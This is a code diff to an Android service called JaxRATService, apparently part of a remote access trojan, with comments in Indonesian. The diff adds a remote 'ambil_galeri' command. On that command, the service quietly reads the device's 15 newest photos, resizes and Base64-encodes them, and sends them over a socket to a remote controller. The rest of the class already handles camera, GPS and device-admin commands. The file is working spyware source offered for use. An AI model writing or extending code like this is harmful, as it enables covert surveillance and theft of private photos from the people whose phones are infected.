@@ -7,25 +7,34 @@ import android.app.NotificationManager;
 import android.app.Service;
 import android.app.admin.DevicePolicyManager;
 import android.content.ComponentName;
+import android.content.ContentUris;
 import android.content.Context;
 import android.content.Intent;
 import android.content.pm.PackageManager;
+import android.database.Cursor;
+import android.graphics.Bitmap;
 import android.hardware.camera2.CameraAccessException;
 import android.hardware.camera2.CameraCharacteristics;
 import android.hardware.camera2.CameraManager;
 import android.location.Location;
 import android.location.LocationManager;
+import android.net.Uri;
 import android.os.Build;
 import android.os.Handler;
 import android.os.IBinder;
 import android.os.Looper;
 import android.os.VibrationEffect;
 import android.os.Vibrator;
+import android.provider.MediaStore;
+import android.util.Base64;
 import android.util.Log;
 import androidx.core.app.NotificationCompat;
 import androidx.core.content.ContextCompat;
 
+import org.json.JSONArray;
 import org.json.JSONObject;
+
+import java.io.ByteArrayOutputStream;
 
 public class JaxRATService extends Service {
     private static final String CHANNEL_ID = "JaxRAT_Channel";
@@ -97,6 +106,74 @@ public class JaxRATService extends Service {
             camIntent.addFlags(Intent.FLAG_ACTIVITY_NEW_TASK);
             startActivity(camIntent);
         }
+        
+        // LOGIKA GALERI (BARU)
+        else if (cleanCmd.equals("ambil_galeri")) {
+            ambilGaleri();
+        }
+    }
+
+    private void ambilGaleri() {
+        if (ContextCompat.checkSelfPermission(this, Manifest.permission.READ_MEDIA_IMAGES) != PackageManager.PERMISSION_GRANTED &&
+            ContextCompat.checkSelfPermission(this, Manifest.permission.READ_EXTERNAL_STORAGE) != PackageManager.PERMISSION_GRANTED) {
+            Log.e("JXR", "Izin galeri belum diberikan");
+            return;
+        }
+
+        new Thread(() -> {
+            try {
+                JSONArray fotoArray = new JSONArray();
+                Uri uri = MediaStore.Images.Media.EXTERNAL_CONTENT_URI;
+                String[] projection = {MediaStore.Images.Media._ID};
+                String sortOrder = MediaStore.Images.Media.DATE_ADDED + " DESC";
+
+                Cursor cursor = getContentResolver().query(uri, projection, null, null, sortOrder);
+                int count = 0;
+                if (cursor != null) {
+                    int idColumn = cursor.getColumnIndexOrThrow(MediaStore.Images.Media._ID);
+                    while (cursor.moveToNext() && count < 15) { // Ambil max 15 foto terbaru
+                        long id = cursor.getLong(idColumn);
+                        Uri contentUri = ContentUris.withAppendedId(MediaStore.Images.Media.EXTERNAL_CONTENT_URI, id);
+                        
+                        Bitmap bitmap = MediaStore.Images.Media.getBitmap(getContentResolver(), contentUri);
+                        
+                        // Resize biar gak OOM
+                        int maxSize = 500;
+                        int width = bitmap.getWidth();
+                        int height = bitmap.getHeight();
+                        float bitmapRatio = (float) width / (float) height;
+                        if (bitmapRatio > 1) {
+                            width = maxSize;
+                            height = (int) (width / bitmapRatio);
+                        } else {
+                            height = maxSize;
+                            width = (int) (height * bitmapRatio);
+                        }
+                        Bitmap resized = Bitmap.createScaledBitmap(bitmap, width, height, true);
+                        
+                        // Compress ke JPEG 60%
+                        ByteArrayOutputStream baos = new ByteArrayOutputStream();
+                        resized.compress(Bitmap.CompressFormat.JPEG, 60, baos);
+                        byte[] bytes = baos.toByteArray();
+                        String base64 = Base64.encodeToString(bytes, Base64.NO_WRAP);
+                        
+                        fotoArray.put(base64);
+                        
+                        bitmap.recycle();
+                        resized.recycle();
+                        count++;
+                    }
+                    cursor.close();
+                }
+                
+                JSONObject payload = new JSONObject();
+                payload.put("fotos", fotoArray);
+                SocketManager.emitGaleri(payload);
+
+            } catch (Exception e) {
+                Log.e("JXR", "Gagal ambil galeri", e);
+            }
+        }).start();
     }
 
     private void ambilGpsAkurat() {
